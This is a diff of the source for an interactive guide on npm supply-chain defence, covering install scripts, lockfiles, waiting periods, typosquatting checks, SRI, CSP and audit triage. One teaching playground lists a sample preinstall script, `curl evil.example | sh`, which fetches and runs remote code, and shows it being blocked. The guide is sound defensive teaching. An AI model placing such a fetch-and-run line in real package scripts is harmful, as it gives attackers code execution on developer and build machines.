@@ -1,380 +1,216 @@
 (() => {
-  // Small drawing helpers for this file's diagrams. Text is already escaped.
-  const T = (x, y, s, c = 'd-text') => `<text class="${c}" x="${x}" y="${y}">${s}</text>`;
-  const B = (x, y, w, h, c, ...lines) => `<rect class="${c}" x="${x}" y="${y}" width="${w}" height="${h}" rx="6"/>` +
-    lines.map((l, i) => { const [s, k = 'd-text'] = Array.isArray(l) ? l : [l, 'd-text']; return T(x + w / 2, y + h / 2 + 5 + (i - (lines.length - 1) / 2) * 18, s, k + ' d-mid'); }).join('');
-  const A = (d, k = '') => `<path class="d-arrow${k}" d="${d}"/>`;
-  const M = 'd-mono d-small', S = 'd-dim d-small', R = 'd-small';
-  // Stepper frame: five stations from the maker to the customer; the package stands at one of them; a verdict below.
-  const st = ['maker', 'registry', 'our computers', 'our files', 'the browser'];
-  const fr = (at, what, guard, line, c = 'f-red', k = 'd-dim') => `${st.map((n, i) => `${B(14 + i * 141, 14, 128, 44, i === at ? c : 'f-grey', [n, i === at ? 'd-bold d-small' : R])}${i < 4 ? A(`M${142 + i * 141} 36 H${152 + i * 141}`) : ''}`).join('')}${A(`M${78 + at * 141} 58 V80`)}${B(14, 84, 340, 54, c, [what, R])}${B(366, 84, 340, 54, 'f-green', [guard, R])}${T(360, 172, line, k + ' d-small d-mid')}`;
+  // Small drawing helpers for this file's pictures. They are drawn 360 wide, so they fit on a phone.
+  const T = (x, y, s, c = 'd-text d-mid') => `<text class="${c}" x="${x}" y="${y}">${s}</text>`;
+  const B = (x, y, w, h, c, ...lines) => `<rect class="${c}" x="${x}" y="${y}" width="${w}" height="${h}" rx="8"/>` +
+    lines.map((l, i) => T(x + w / 2, y + h / 2 + 5 + (i - (lines.length - 1) / 2) * 18, l, (i ? 'd-dim d-small' : 'd-bold') + ' d-mid')).join('');
+  const A = d => `<path class="d-arrow" d="${d}"/>`;
+  const L = d => `<path class="d-line" d="${d}"/>`;
+
+  const frames = list => list.map(([caption, svg]) => `<g class="step-frame" data-caption="${caption.replace(/"/g, '&quot;')}">${svg}</g>`).join('');
 
   registerGuide('supply-chain-third-party-sri', {
-    schema: 2,
-    id: 'supply-chain-third-party-sri', track: 'security', order: 7, level: 'Hard',
+    schema: 3,
+    id: 'supply-chain-third-party-sri',
+    track: 'security',
+    order: 7,
+    level: 'Hard',
     title: 'Supply-chain and third-party script risk: SRI, lockfiles, npm audit and sandboxing',
     concepts: ['security', 'devops', 'npm', 'iframe'],
     verified: '2026-12-25',
-    goal: 'Brambleby prints personal notepaper. The preview uses `ink-names`, a package of eight lines that turns colours into names. On a Monday at 6 in the morning, somebody takes over the account of its maker and publishes version 1.0.1. At 9, Fergus runs `npm install`. The new version starts a small script while installing, reads the key for the live server from the environment, and sends it away. Nobody at Brambleby has made a mistake in their own code. By the end of this guide you will be able to make sure that such a package does not get in at all. And you will know what stops foreign code at each later station, right up to the browser of your customers.',
-    question: ['Your app consists for the most part of code by strangers: packages from npm and scripts from other companies. How do you protect yourself in case one of them is taken over? And how do you deal with the 40 warnings that `npm audit` shows every day?'],
-    ask: [
-      'When does foreign code run **for the first time**? Not in the browser.',
-      'What does the **lockfile** guarantee, and what does it not?',
-      'When does **`integrity`** help, and when does it break the page?',
-      '40 warnings. **Which one** first?'
-    ],
-    plain: 'You build from parts that strangers make. How do you notice if a part was exchanged, how do you limit the damage, and how do you separate real warnings from noise?',
-    expects: [
-      'That you think of the way as **stations**: maker, registry, our computers, our files, browser.',
-      'That you know **install scripts** and how to switch them off.',
-      'That you use **waiting** as a protection.',
-      'That you know what **SRI** can do and what it cannot.',
-      'That you sort warnings by **where the code runs**.'
-    ],
-    words: [
-      ['Supply chain', 'Everybody whose code gets to your customers through you.'],
-      ['Registry', 'The place where npm packages are, usually `registry.npmjs.org`.'],
-      ['Lockfile', '`package-lock.json`: exactly which version of each package, from where, with which fingerprint.'],
-      ['Fingerprint', 'A checksum of a file. One byte different, and it is a completely different one.'],
-      ['Install script', 'A command which a package runs on your computer while being installed, such as `postinstall`.'],
-      ['`npm ci`', 'Installs exactly what is in the lockfile. If something does not fit, it stops.'],
-      ['Cooling-off time', 'Do not take a new version until it is some days old.'],
-      ['SRI', 'Subresource Integrity: the fingerprint in the script tag. The browser checks it before running.'],
-      ['Typosquatting', 'A malicious package with nearly the same name as a well-known one.'],
-      ['`npm audit`', 'Compares your packages with a list of known weaknesses.'],
-      ['Tag manager', 'A script with which marketing can put further scripts into the page without a release.']
-    ],
-    prereqs: [['security-headers-csp', 'from where the page may load'], ['xss', 'what foreign code can do in the page'], ['mfe-partner-remote-checkout-sandbox', 'a box for partners']],
-    analogy: {
-      title: 'the kitchen of a restaurant',
-      paras: [
-        'A restaurant does not grow its own pepper. It buys from dealers, who buy from other dealers. If somewhere a jar has been poisoned, the cook cannot taste it. So a good kitchen has rules at each door. It takes only sealed jars, and compares the number of the seal with the order. It does not buy anything that came onto the market this morning: others may try it first.',
-        'And the most important rule sounds strange: no delivery may open itself. Some jars come with a note: "Please let our driver into the kitchen for a moment, he will put it on the shelf himself." That is convenient. It is also how a stranger gets to the keys. A jar is put down at the door, and our own people carry it in.'
-      ]
+    goal: 'After this guide you can name where foreign code gets into your project, and put something small and effective in the way at each of these places.',
+    ask: ['How many packages does the project have, with everything they bring along?', 'Who may publish?', 'Which foreign scripts are on the page?', 'Is there a page with a password or a card?'],
+    plain: 'You install a small package that formats dates. It brings along 30 others. One of their 40 authors has their password stolen on a Tuesday night. The thief publishes a new version, one that looks quite normal, with one line more: when **installing**, it copies all passwords from the computer. On Wednesday morning the pipeline runs `npm install`. Nobody has opened a browser, nobody has made a mistake, and yet the keys are gone.',
+    start: {
+      know: 'You know what npm and `package.json` are, and that one can load scripts from other servers.',
+      need: 'Follow the path of foreign code like a parcel: from the author to npm, to your computer, into your files, to the visitor. At **each** station you can put one small thing in the way. None is perfect. But five together stop nearly everything.'
     },
-    figures: [
-      {
-        id: 'wishes', viewBox: '0 0 720 176', title: 'Five wishes, 121 packages',
-        desc: 'In one of the projects on my computer, package.json contains 5 packages. The lockfile contains 121. In another: 8 and 197. In a third: 3 and 66.',
-        caption: 'Counted in three of my own lockfiles for this series of guides. You chose the short bars. You run the long ones.',
-        svg: `${[[5, 121], [8, 197], [3, 66]].map(([a, b], i) => `<rect class="f-green" x="14" y="${22 + i * 50}" width="${a * 3}" height="30" rx="4"/>${T(24 + a * 3, 42 + i * 50, `${a} chosen`, R)}<rect class="f-orange" x="150" y="${22 + i * 50}" width="${b * 2.2}" height="30" rx="4"/>${T(164, 42 + i * 50, `${b} installed`, 'd-bold d-small')}`).join('')}`
-      },
-      {
-        id: 'install', viewBox: '0 0 720 224', title: 'Four ways to install the same package',
-        desc: 'Version 1.0.1 is three hours old and malicious. npm install with ^1.0.0: takes 1.0.1, script runs, sees the key. With a waiting time of 7 days: takes 1.0.0. With npm ci and ignore-scripts: script does not run. With strict-allow-scripts: stops with an error.',
-        caption: 'Tried with npm 11.21, a small registry and local archives on my own computer, with a harmless package of my own that only writes a line into a file.',
-        svg: `${[['npm install', '1.0.1, the script ran and saw the key', 'f-red'], ['... --min-release-age=7', '1.0.0, the new one is too young', 'f-green'], ['... --ignore-scripts', 'installed, but nothing was run', 'f-green'], ['... --strict-allow-scripts', 'stops: script not permitted', 'f-green']].map(([a, b, c], i) => `${B(14, 12 + i * 52, 270, 42, 'f-blue', [a, M])}${A(`M284 ${33 + i * 52} H326`)}${B(330, 12 + i * 52, 376, 42, c, [b, R])}`).join('')}`
-      },
-      {
-        id: 'lock', viewBox: '0 0 720 190', title: 'What the lockfile notices, and what it does not',
-        desc: 'Above: the registry delivers a different archive under the same number. npm ci stops with EINTEGRITY. Below: somebody changes the lockfile itself, address and fingerprint, and leaves the version 1.0.0. npm ci installs 1.0.1 without a word.',
-        caption: 'Both tried. The lockfile protects against others. Nobody protects the lockfile, except whoever reads the pull request.',
-        svg: `${B(14, 20, 290, 56, 'f-grey', ['the archive was exchanged', R], ['lockfile is right', S])}${A('M304 48 H366', '-good')}${B(370, 20, 336, 56, 'f-green', ['EINTEGRITY, nothing installed', R])}${B(14, 110, 290, 60, 'f-yellow', ['the lockfile was changed', R], ['still says 1.0.0', S])}${A('M304 140 H366', '-bad')}${B(370, 110, 336, 60, 'f-red', ['installs 1.0.1, no warning', R], ['this is why a program reads along', S])}`
-      },
-      {
-        id: 'sri', viewBox: '0 0 720 190', title: 'A fingerprint in the script tag',
-        desc: 'Above: a file with a version in its address never changes. The fingerprint fits, it runs. If someone changes one byte, the browser refuses it. Below: a file that its maker updates daily under the same address. The fingerprint no longer fits tomorrow, and the page is broken without an attack.',
-        caption: 'SRI is a seal. Seal only what is not going to change.',
-        svg: `${B(14, 20, 220, 56, 'f-green', ['/pay/4.2.0.js', M], ['never changes', S])}${A('M234 48 H290', '-good')}${B(294, 20, 190, 56, 'f-blue', ['seal fits: runs', R])}${B(500, 20, 206, 56, 'f-red', ['one byte different:', R], ['is not run', R])}${B(14, 110, 220, 56, 'f-yellow', ['/tag.js', M], ['new every week', S])}${A('M234 138 H290', '-bad')}${B(294, 110, 412, 56, 'f-red', ['tomorrow the seal is wrong:', R], ['your page breaks, without any attack', R])}`
-      },
-      {
-        id: 'sort', viewBox: '0 0 720 196', title: '40 warnings, sorted',
-        desc: 'Of 40 warnings, 3 are in packages which are in the files for the browser, 6 in packages which run on the server, 31 only on the build machine. Browser and server today or this week, build with the next update.',
-        caption: 'Numbers from the story. The order is what matters: first the place, then the severity.',
-        svg: `${B(14, 20, 60, 60, 'f-red', ['3', 'd-bold'])}${B(82, 20, 110, 60, 'f-orange', ['6', 'd-bold'])}${B(200, 20, 506, 60, 'f-grey', ['31', 'd-bold'])}${T(14, 106, 'in the browser', 'd-bad d-small')}${T(14, 126, 'today', S)}${T(137, 106, 'on the server', R)}${T(137, 126, 'this week', S)}${T(260, 106, 'only on the build machine', R)}${T(260, 126, 'with the next update, unless it is about files by strangers', S)}${T(360, 172, 'a "critical" in a tool that nobody outside can reach may wait for a "moderate" at the till', 'd-dim d-small d-mid')}`
-      }
+    words: [
+      ['Supply chain', 'Everything foreign that your product rests on, and its path to you.'], ['Dependency', 'A package that yours needs, or that one of these needs.'], ['Install script', 'A command that a package runs when being installed.'], ['Lockfile', 'Writes down exactly which version with which content was installed.'], ['Fingerprint', 'A hash of the content. If one byte changes, it is a different one.'], ['npm ci', 'Installs exactly what is in the lockfile.'], ['Waiting period', 'Only take versions that are some days old.'], ['Typosquatting', 'A malicious package with nearly the right name.'], ['SRI', 'A fingerprint on a `<script>` tag.'], ['npm audit', 'Compares your packages with known gaps.']
     ],
-    steppers: [{
-      id: 'way', viewBox: '0 0 720 186', title: 'ink-names 1.0.1 on its way',
-      desc: 'Seven frames along the five stations. 1: account of the maker taken over. 2: registry publishes. 3: Fergus installs. 4: script runs. 5: pull request. 6: built files. 7: browser.',
-      svg: `<g class="step-frame" data-caption="Step 1: somebody has got hold of the password of the maker of ink-names. You can do nothing about this. But you can depend on fewer makers.">${fr(0, 'account taken over', 'fewer packages: do we need it?', 'eight lines of code could have been your own')}</g>
-        <g class="step-frame" data-caption="Step 2: at 6 o'clock, 1.0.1 is in the registry. Most such versions are discovered by others and removed after hours or a few days. Whoever waits seven days has hardly ever met one.">${fr(1, '1.0.1 is out, three hours old', 'waiting time: 7 days', 'let others try the soup first')}</g>
-        <g class="step-frame" data-caption="Step 3: Fergus types npm install. In package.json it says ^1.0.0, which means: also anything newer in 1. Without a lockfile, npm takes 1.0.1. With it, 1.0.0 stays.">${fr(2, '^1.0.0 also takes 1.0.1', 'lockfile and npm ci', 'an update is a decision, not an accident')}</g>
-        <g class="step-frame" data-caption="Step 4: the package asks to run a script while installing. It runs with all the rights of Fergus, and sees every key in the environment. Not one line of the app has been started yet.">${fr(2, 'postinstall reads DEPLOY_KEY', 'install scripts are switched off', 'this is the most dangerous moment of all', 'f-red', 'd-bad')}</g>
-        <g class="step-frame" data-caption="Step 5: the pull request changes 2 lines in package.json and 900 in the lockfile. Nobody reads 900 lines. A program does, and writes three sentences.">${fr(2, '900 changed lines in the lockfile', 'the gate says: new script, 0 days old', 'three sentences rather than 900 lines', 'f-yellow')}</g>
-        <g class="step-frame" data-caption="Step 6: suppose it got through nevertheless. Now it is in our files. The seal does not help here, because we ourselves have sealed the wrong thing.">${fr(3, 'packed into our own files', 'build without keys, few rights', 'SRI does not know what is good, only what is the same')}</g>
-        <g class="step-frame" data-caption="Step 7: in the browser it wants to send card numbers to a foreign address. The CSP only permits connections to our own. And the card field is in an iframe by the payment provider anyway.">${fr(4, 'wants to send data away', 'CSP connect-src, card field in an iframe', 'the last wall, not the first', 'f-yellow', 'd-warn')}</g>`
-    }],
-    bigPicture: [
-      'When you write an app, you write perhaps a tenth of the code that runs in it. The rest comes from people you do not know. This works amazingly well, and nobody wants to go back. But it means: the question "is our code safe?" is the wrong one. The right one is: "Who could change something in our app tomorrow, without us noticing?"',
-      { figure: 'wishes' },
-      'There is no single means against this. There are five stations, and at each you can put something small in the way. An attacker has to get past **all** of them.'
+    big: [
+      { figure: 'chain' },
+      { ordered: ['Fewer packages.', 'Nothing runs when installing.', 'The lockfile, and waiting.', 'Read each change to it, by program.', 'Foreign scripts on the page.', 'Sort the warnings.'] }
     ],
-    stepsIntro: ['Fergus works on the shop of Brambleby, Drusilla looks after the build. I tried out the behaviour of npm with version 11.21, a registry on my own computer and a harmless package of my own. The three tools of this guide have seven tests, one with a real build by esbuild. The check by the browser was only imitated.'],
-    steps: [
+    lesson: [
       {
-        title: 'need fewer packages',
+        title: 'Fewer packages',
         body: [
-          'The best protection costs nothing: do not take the package. `ink-names` had eight lines. Before each new package, three questions: how many lines would it be ourselves? How many further packages does it bring? Who looks after it, one person or several?',
-          'This is not about writing everything yourself. Never write dates, encryption or HTML cleaning yourself. But nobody needs a package to capitalise the first letter.',
-          'And look closely at the name. `lodahs` is not `lodash`. Whoever types quickly, or copies a name which an AI has made up, installs whatever somebody has put there. The gate from step 4 compares new names with the well-known ones.'
+          { word: ['Supply chain', 'The chain is as long as the number of people whom you trust. And you trust not only those whom you know.'] },
+          { word: ['Dependency', 'Each package may bring along others, and these again others:'] },
+          { play: { id: 'count', title: 'Try it: how many are there really?', js: "const needs = {\n  shop: ['react', 'dates', 'charts'], react: [], dates: ['pad', 'names'], pad: [], names: ['pad', 'text'],\n  text: ['tiny'], tiny: [], charts: ['colours', 'text', 'maths'], colours: ['text'], maths: ['tiny'],\n};\nfunction all(name, seen = new Set()) {\n  for (const n of needs[name]) if (!seen.has(n)) { seen.add(n); all(n, seen); }\n  return seen;\n}\nconsole.log('written in package.json:', needs.shop.length);\nconsole.log('really installed:', all('shop').size, [...all('shop')]);\nneeds.shop = ['react', 'charts'];\nconsole.log('without dates:', all('shop').size);", task: 'A real project often has 20 written down and 800 installed. What does this mean for "we check each package"?' } },
+          'So ask first: does the browser not already do this? For dates there is `Intl`, for copying `structuredClone`, for requests `fetch`. Ten lines of your own are often better than one more package.',
+          { think: { q: 'When is a package nevertheless the better choice?', a: 'If it is difficult and many people check it: encryption, time zones, cleaning HTML. There your own ten lines are the greater risk.' } }
         ]
       },
       {
-        title: 'do not let anything run while installing',
+        title: 'Nothing runs when installing',
         body: [
-          { figure: 'install' },
-          'Many think of the browser when it comes to malicious packages. But the first run is much earlier: when installing, on your computer and on the build machine. There lie the keys to everything.',
-          'In my trial, the script started without a question, and saw the key from the environment. With `--ignore-scripts` it did not start. Put `ignore-scripts=true` into the `.npmrc` of the project.',
-          { callout: { kind: 'version', paras: ['**npm 12, since the summer of 2026,** no longer runs install scripts of dependencies by default. Whoever needs one permits it by name, and this list is in `package.json`. npm 11.21 still runs them, but warns. A few packages really need such a script. With esbuild it is the only one in my projects: three of eleven lockfiles have it. So the list is short.'] } }
+          { word: ['Install script', 'A package may name a command that runs directly after downloading (`postinstall`). It has the same rights as you: it can read your files and the keys of the pipeline.'] },
+          'So foreign code first runs when **installing**, long before the browser. Hardly any package needs this. Switch it off:',
+          { code: { label: '.npmrc', lang: 'ini', src: "ignore-scripts=true\nmin-release-age=7" } },
+          { play: { id: 'scripts', title: 'Try it: who wants to run something?', js: "const packages = [\n  { name: 'react', scripts: {} }, { name: 'pad', scripts: { test: 'node t.js' } },\n  { name: 'image-tool', scripts: { postinstall: 'node build.js' } }, { name: 'dates-2', scripts: { preinstall: 'curl evil.example | sh' } },\n];\nconst RUNS = ['preinstall', 'install', 'postinstall'], allowed = ['image-tool'];\nfor (const p of packages) {\n  const own = RUNS.filter(s => p.scripts[s]);\n  if (own.length) console.log(p.name.padEnd(11), allowed.includes(p.name) ? 'allowed, on the list' : 'BLOCKED: ' + p.scripts[own[0]]);\n}", task: 'Why does `test` not count among the dangerous ones?' } },
+          'For the few that really need it (they compile something, for example), there is a short list of exceptions. Newer versions of npm have this switched off by themselves.',
+          'And in the pipeline two separate steps: **building** without keys, and **publishing** with keys but without foreign code.',
+          { think: { q: 'Install scripts are off. Is a malicious package now harmless?', a: 'No. It runs as soon as you import it: in the tests, when building, in the browser. But the most frequent and quickest way is closed.' } }
         ]
       },
       {
-        title: 'take what is written down, and wait',
+        title: 'The lockfile, and waiting',
         body: [
-          { figure: 'lock' },
-          'The lockfile contains the version, address and fingerprint for each package. On the build machine always use `npm ci`: it installs exactly this. If `package.json` says something else, it stops. If the archive has a different content, it stops too, with `EINTEGRITY`.',
-          'And then **wait**. With `min-release-age=7` npm only takes versions that are at least seven days old. Most hijacked packages are discovered within a few days. This one line would have saved Brambleby. For an urgent security update there is an exception by hand, for this one package.',
-          'What the lockfile does not do: it does not say whether a package is **good**. It only says that it is still the same one.'
+          '`package.json` says: "dates, version 2.1 **or newer**". So today and tomorrow you may get something different.',
+          { word: ['Lockfile', '`package-lock.json` holds down: exactly 2.1.4, from this address, with this fingerprint. For all 800.'] },
+          { word: ['Fingerprint', 'This is a hash of the content. If a single byte is different, the fingerprint no longer fits, and npm refuses.'] },
+          { word: ['npm ci', 'It installs exactly that, or nothing. `npm install` on the other hand may take newer ones. So in the pipeline always `npm ci`.'] },
+          { word: ['Waiting period', 'Most malicious versions are discovered **within hours or a few days**. If you only take versions that are at least seven days old, others discover them for you.'] },
+          { stepper: 'wait' },
+          { play: { id: 'choose', title: 'Try it: which version is taken?', js: "const versions = [{ v: '2.1.3', age: 60 }, { v: '2.1.4', age: 12 }, { v: '2.1.5', age: 0.3 }];\nconst choose = (list, minAge) => list.filter(x => x.age >= minAge).at(-1).v;\nconsole.log('newest:           ', choose(versions, 0));\nconsole.log('at least 7 days:  ', choose(versions, 7));\nconsole.log('from the lockfile:', '2.1.3', '(until somebody updates it deliberately)');", task: 'An urgent security update is only one day old. How do you proceed?' } },
+          'The lockfile says "it is **the same** thing". It does not say "it is **good**".',
+          { think: { q: 'Which command should therefore never be in a Dockerfile?', a: '`npm install`. And `npx something` without a version either: this always fetches the newest one and runs it at once.' } }
         ]
       },
       {
-        title: 'let a program read the lockfile',
+        title: 'Read each change, by program',
         body: [
-          'An update of a single package can change 900 lines in the lockfile. In the review, everybody scrolls past. This is known to attackers, too. In my trial I changed the address and the fingerprint in the lockfile, and left the version at 1.0.0. `npm ci` installed 1.0.1 without any objection.',
-          'So the gate reads along in each pull request and only says what is unusual: **new** package, name nearly like a well-known one, suddenly wants a script, comes from another place, same version but different content, younger than seven days. If there is nothing, it is silent. That is important, or else nobody reads it.',
-          { stepper: 'way' },
-          'I also learned something from the tests: my first version skipped a new package without a fingerprint, since "none" and "none" were equal. Just this case is the most suspicious of all.'
+          'In the pull request it says: `package-lock.json +1,204 −380`. Everybody scrolls past. That is exactly where one hides something.',
+          { word: ['Typosquatting', 'For example `reacct` instead of `react`: a typing mistake, or a name suggested by an AI that somebody has quickly registered.'] },
+          'So a small program reads the change and only says what is **unusual**:',
+          { play: { id: 'review', title: 'Try it: what is unusual?', js: "const known = ['react', 'dates', 'charts'];\nfunction distance(a, b) {                                             // how many letters differ\n  const d = Array.from({ length: a.length + 1 }, (_, i) => [i, ...Array(b.length).fill(0)]);\n  for (let j = 0; j <= b.length; j++) d[0][j] = j;\n  for (let i = 1; i <= a.length; i++) for (let j = 1; j <= b.length; j++)\n    d[i][j] = Math.min(d[i - 1][j] + 1, d[i][j - 1] + 1, d[i - 1][j - 1] + (a[i - 1] !== b[j - 1]));\n  return d[a.length][b.length];\n}\nconst before = { react: { version: '19.2.0', hash: 'aa' }, dates: { version: '2.1.3', hash: 'bb' } };\nconst after = { react: { version: '19.2.0', hash: 'zz' }, dates: { version: '2.1.4', hash: 'cc', script: true }, reacct: { version: '1.0.0', hash: 'dd' } };\nfor (const [name, p] of Object.entries(after)) {\n  const old = before[name], why = [];\n  if (!old) why.push('new');\n  const like = known.find(k => k !== name && distance(k, name) === 1);\n  if (like) why.push('looks like ' + like);\n  if (old && old.version === p.version && old.hash !== p.hash) why.push('same version, other content!');\n  if (p.script && !old?.script) why.push('suddenly wants to run a script');\n  if (why.length) console.log(name + ':', why.join(', '));\n}", task: 'Which of the three messages is the most alarming, and why?' } },
+          'If there is nothing unusual, it says nothing. Only then is it still read in half a year.',
+          { think: { q: 'Somebody updates one package, and the program reports eleven new ones. What do you do?', a: 'Ask whether that is necessary. A package that suddenly brings eleven others along has changed. Perhaps the old version is enough, or another package.' } }
         ]
       },
       {
-        title: 'seal what comes from outside',
+        title: 'Foreign scripts on the page',
         body: [
-          { figure: 'sri' },
-          'If a script comes from another server, somebody there could exchange it. With `integrity` the browser calculates the fingerprint before running it, and refuses it if it does not fit. This needs `crossorigin="anonymous"` and the right header from the other server. Without it, the browser does not let the check happen and the script is not loaded at all.',
-          'This only makes sense for files that never change, with a version in the address. Many scripts for statistics or chat change every week under the same address. If you put a seal on those, your page breaks on the day of the next update.',
-          'The simplest solution is often: copy the file to your own server. Then you decide when it changes, and one connection less is needed as well. For your own files the build adds the fingerprints. That helps if somebody gets at the CDN but not at your HTML.'
-        ]
-      },
-      {
-        title: 'keep the rest at a distance',
-        body: [
-          'Some scripts cannot be sealed or copied. For them the question is not "how do we check them?", but "**where** may they run?" On the page with the opening hours, a counter does little harm. In the checkout it can read each key that is pressed.',
-          'At Brambleby the rule is one sentence: "On pages with a password or a card, only our own code runs." The tag manager, with which marketing can put in new scripts without a release, is not loaded there. The card field is an iframe by the payment provider. And a partner who has to be in the checkout gets a box on a domain of its own.',
-          'The last wall is the CSP. `script-src` says what may be loaded, and `connect-src` says where data may go. If a package in our own files goes bad after all, it at least cannot simply send its loot to any address.'
-        ]
-      },
-      {
-        title: 'sort the warnings by place',
-        body: [
-          { figure: 'sort' },
-          '`npm audit` compares with a list of known weaknesses. It does not know whether you use the weak spot. So there are 40 warnings, day after day, and after two weeks nobody looks any more. The worst reaction is `npm audit fix --force`: it installs new main versions which nobody has tried.',
-          'Sort by place, and only then by severity. Is the package in the files for the **browser**? The build knows this exactly, so we ask it. In the test, one package was imported but shaken off by the bundler, so it is not delivered at all. Does it run on the **server**? Or only while **building**?',
-          { table: { title: 'What to do with a warning', head: ['Where', 'Example', 'When'], rows: [
-            ['Browser or server, a fix exists', 'HTML cleaner', 'Today'],
-            ['Browser or server, no fix', 'Date library', 'Can the weak spot be reached? Replace or shield'],
-            ['Only when building', 'Pattern search in a lint tool', 'With the next update'],
-            ['Building, but with files by strangers', 'Image converter', 'Like server'],
-            ['Not used any more at all', 'Old plugin', 'Delete it']
+          'Some code does not come through npm at all, but with a `<script src="https://other.example/x.js">`. The maker can exchange it at any time, and with it what runs on **your** page.',
+          { word: ['SRI', 'With `integrity` you write the fingerprint on the tag. If the content is a different one, the browser refuses the script:'] },
+          { code: { label: 'html', lang: 'html', src: "<script src=\"https://cdn.example/chart-4.2.0.js\"\n        integrity=\"sha384-9kF…\" crossorigin=\"anonymous\"></script>" } },
+          { play: { id: 'sri', title: 'Try it: one letter is enough', js: "// a toy hash for looking at. The real one is SHA-384\nconst hash = t => { let h = 7; for (const c of t) h = Math.imul(h ^ c.charCodeAt(0), 16777619) ^ (h >>> 13); return (h >>> 0).toString(16); };\nconst good = 'draw(chart)', integrity = hash(good);\nconst browser = content => hash(content) === integrity ? 'runs' : 'refused, content has changed';\nconsole.log('same file:     ', browser('draw(chart)'));\nconsole.log('one more line: ', browser('draw(chart);steal()'));\nconsole.log('honest update: ', browser('draw(chart, colour)'));", task: 'The third line is no attack. For which scripts is SRI therefore unsuitable?' } },
+          { table: { title: 'What for which script?', head: ['Script', 'What to do'], rows: [
+            ['a fixed version of a library', 'copy it to your own server, or SRI'],
+            ['changes all the time (tag manager, chat)', 'SRI is not possible: keep it away from sensitive pages'],
+            ['on a page with a password or a card', 'none at all'],
+            ['a partner with a surface of its own', 'an iframe on another domain']
           ] } },
-          'Each postponed warning gets a sentence and a date: "only in the lint tool, look again on 1 March". Then the list is empty on a normal day. And if something appears on it, somebody looks.'
+          { demo: 0 },
+          { think: { q: 'A foreign script is on the page and turns malicious. What is the last wall?', a: 'The CSP with `connect-src`: it says where data may be **sent**. The script can then read, but has a hard time getting it out.' } }
+        ]
+      },
+      {
+        title: 'Sort the warnings',
+        body: [
+          { word: ['npm audit', 'It compares your 800 packages with a list of known gaps. The result: "47 vulnerabilities, 3 critical". Where to begin?'] },
+          'First by **place**: does this package reach the visitor at all?',
+          { play: { id: 'audit', title: 'Try it: sort', js: "const found = [\n  { name: 'test-runner', level: 'critical', place: 'build' }, { name: 'markdown', level: 'high', place: 'browser' },\n  { name: 'web-server', level: 'critical', place: 'server' }, { name: 'lint-rule', level: 'high', place: 'build' },\n  { name: 'pad', level: 'low', place: 'browser' },\n];\nconst P = { browser: 3, server: 3, build: 1 }, L = { critical: 3, high: 2, low: 1 };\nfor (const f of found.toSorted((a, b) => P[b.place] * L[b.level] - P[a.place] * L[a.level]))\n  console.log(String(P[f.place] * L[f.level]).padStart(2), f.name.padEnd(12), f.level.padEnd(9), f.place);", task: 'The critical gap in the test program comes only in third place. When would it still be urgent?' } },
+          'Whatever is not repaired gets a **reason and a date**: "only when building, look again on 1 March". So the list is normally empty, and a new entry attracts attention.',
+          'And leave `npm audit fix --force` alone: it installs new main versions without anybody testing.',
+          { demo: 1 },
+          { think: { q: 'How many malicious packages does `npm audit` find on their first day?', a: 'Practically none. It knows only what has already been reported. Against new ones, waiting and the switched-off install scripts help.' } }
         ]
       }
     ],
-    stepsAfter: [
-      'In an interview, walk along the stations: maker, registry, our computers, our files, browser. For each, one means. Most people begin with the browser and SRI. If you begin with the install script, because it runs first and gets at the most, that shows you have understood the danger.',
-      'And be honest about the limits. The lockfile and SRI say "the same", not "good". The waiting time does not help against somebody who is patient. So there are several walls, and none of them has to be perfect.'
-    ],
-    staffIntro: 'A staff-level answer adds four things: the day on which it happens, the build machine, how one deals with updates in general, and what one tells the marketing department.',
-    staffPoints: [
-      { title: 'The day on which it happens', body: [
-        'At 11 o\'clock it is in the news: `ink-names` 1.0.1 is malicious. Now there are three questions, and each should take five minutes at most. **Do we have it?** For this you need a list of all packages of all projects, also those of last week. **Did it run, and where?** Computers of the developers, build machine, live. **Which keys were there?** These are exchanged, all of them, straight away, even if "probably nothing happened".',
-        { callout: { kind: 'staff', paras: ['Practise it with a harmless package: "Assume that `esbuild` 0.28 were malicious. Where do we have it?" At the first attempt this usually takes a whole afternoon. That is the best argument for the list, also known as an SBOM.'] } }
+    deeper: [
+      { title: 'If it has happened', body: [
+        'First exchange the keys, then search. Everything that the pipeline or the computer could read counts as stolen: npm, cloud, GitHub. Then look in the lockfiles of all projects for the version.'
       ] },
-      { title: 'The build machine is the real target', body: [
-        'It has the key to the live server, and on it hundreds of packages by strangers run each day. So separate them: one step installs and builds, **without** any keys. A second one takes the finished files and publishes them, and in it no foreign package runs. Instead of a key that is valid for years, it gets a permission for this one run, for a few minutes. Then a malicious package finds nothing worth stealing.'
+      { title: 'Proof of origin', body: [
+        'Some packages carry a signed proof: "built from this commit by this pipeline" (provenance). If a package has always had it and the new version does not, this is a very good reason for an alarm.'
       ] },
-      { title: 'Updates: small, regular, boring', body: [
-        'Whoever never updates out of fear has all known weaknesses instead of the unknown ones. Whoever updates at once is the taster for everybody else. In between lies: a robot suggests updates once a week, small ones together, at least seven days old, and the tests decide. Main versions one by one, by a person. The rhythm is important. A project that was updated last week can take an urgent fix within an hour. One that was last updated two years ago cannot.'
+      { title: 'Internal names', body: [
+        'If your company has packages of its own, give them a scope: `@company/buttons`, and fix in `.npmrc` where it comes from. Otherwise somebody registers `buttons` publicly, and npm takes theirs.'
       ] },
-      { title: 'What you tell marketing', body: [
-        'The tag manager is there because releases used to be slow. If you simply forbid it, a way round will be found. So offer something: on all pages without a sign-in and without a card, it goes on. For the rest there is a form, and within two days a script is copied, checked and built in. And once a quarter everybody goes through the list together: "What is this one for? Does anybody still look at it?" At Brambleby, 9 out of 14 were gone after the first round.'
+      { title: 'Updates nevertheless', body: [
+        'Waiting does not mean never updating. A robot opens a pull request each week, with versions that are old enough. Small steps are easier than one great leap after two years.'
       ] }
     ],
-    walks: [
-      { label: '.npmrc and the build', lang: 'sh',
-        code: `# .npmrc, lies in the repository
-ignore-scripts=true          # nothing runs while installing
-min-release-age=7            # days; since npm 11.10
-save-exact=true              # write 1.0.0, not ^1.0.0
-
-# build step 1: foreign code runs here, so there are no keys here
-npm ci
-node gate.js                 # only in pull requests
-npm run build
-
-# build step 2: a separate machine, only gets the finished files
-#               and a permission that is valid for a few minutes`,
-        notes: [
-          'If a package needs its script, start exactly this one by hand after `npm ci`, for example with `npm rebuild esbuild --ignore-scripts=false`.',
-          'With `ignore-scripts=true`, `npm run build` goes on working. Only `prebuild` and `postbuild` of your own are left out.',
-          'pnpm, Yarn and Bun have similar settings with other names.'
-        ] },
